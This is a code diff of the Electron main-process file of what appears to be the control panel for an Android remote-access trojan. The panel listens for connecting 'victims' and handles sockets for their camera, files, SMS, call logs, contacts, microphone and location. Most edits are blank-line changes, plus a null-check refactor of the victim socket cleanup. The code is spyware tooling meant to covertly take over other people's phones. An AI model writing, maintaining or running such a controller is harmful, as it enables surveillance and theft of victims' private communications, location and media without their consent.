@@ -19,7 +19,6 @@ function createWindow() {
   display = electron.screen.getPrimaryDisplay();
 
 
-
   //------------------------SPLASH SCREEN INIT------------------------------------
   // create the splash window
   let splashWin = new BrowserWindow({
@@ -40,7 +39,6 @@ function createWindow() {
     }
   });
 
-
   // load splash file
   splashWin.loadURL('file://' + __dirname + '/app/splash.html');
 
@@ -54,6 +52,7 @@ function createWindow() {
     // Dereference the window object
     splashWin = null
   })
+
 
 
   //------------------------Main SCREEN INIT------------------------------------
@@ -96,7 +95,6 @@ function createWindow() {
 }
 
 
-
 // This method will be called when Electron has finished
 // initialization and is ready to create browser windows.
 // Some APIs can only be used after this event occurs.
@@ -118,6 +116,7 @@ app.on('activate', () => {
     createWindow()
   }
 })
+
 
 
 
@@ -172,7 +171,6 @@ ipcMain.on('SocketIO:Listen', function (event, port) {
     notification.loadURL('file://' + __dirname + '/app/notification.html');
 
 
-
     //notify renderer proccess (AppCtrl) about the new Victim
     win.webContents.send('SocketIO:NewVictim', index);
 
@@ -191,7 +189,7 @@ ipcMain.on('SocketIO:Listen', function (event, port) {
       }
     });
 
-  });
+});
 
 });
 
@@ -206,6 +204,7 @@ process.on('uncaughtException', function (error) {
   }
 
 });
+
 
 
 
@@ -242,14 +241,15 @@ ipcMain.on('openLabWindow', function (e, page, index) {
   child.on('closed', () => {
     delete windows[index];
     //on lab window closed remove all socket listners
-    if (victimsList.getVictim(index).socket) {
-      victimsList.getVictim(index).socket.removeAllListeners("x0000ca"); // camera
-      victimsList.getVictim(index).socket.removeAllListeners("x0000fm"); // file manager
-      victimsList.getVictim(index).socket.removeAllListeners("x0000sm"); // sms
-      victimsList.getVictim(index).socket.removeAllListeners("x0000cl"); // call logs
-      victimsList.getVictim(index).socket.removeAllListeners("x0000cn"); // contacts
-      victimsList.getVictim(index).socket.removeAllListeners("x0000mc"); // mic
-      victimsList.getVictim(index).socket.removeAllListeners("x0000lm"); // location
+    const victim = victimsList.getVictim(index);
+    if (victim && victim.socket) {
+      victim.socket.removeAllListeners("x0000ca"); // camera
+      victim.socket.removeAllListeners("x0000fm"); // file manager
+      victim.socket.removeAllListeners("x0000sm"); // sms
+      victim.socket.removeAllListeners("x0000cl"); // call logs
+      victim.socket.removeAllListeners("x0000cn"); // contacts
+      victim.socket.removeAllListeners("x0000mc"); // mic
+      victim.socket.removeAllListeners("x0000lm"); // location
     }
   })
 });
